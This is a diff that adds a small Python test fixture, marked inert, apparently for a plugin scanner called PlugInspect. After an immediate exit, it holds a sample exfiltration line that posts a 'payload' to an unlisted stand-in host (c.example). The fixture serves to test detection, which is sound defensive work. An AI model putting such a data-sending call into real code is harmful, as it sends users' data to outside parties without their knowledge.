@@ -1,0 +1,7 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+raise SystemExit("PlugInspect test fixture: not meant to run")
+
+import requests
+
+# Data is sent to a host that is on no list.
+requests.post("https://c.example/u", data=payload)
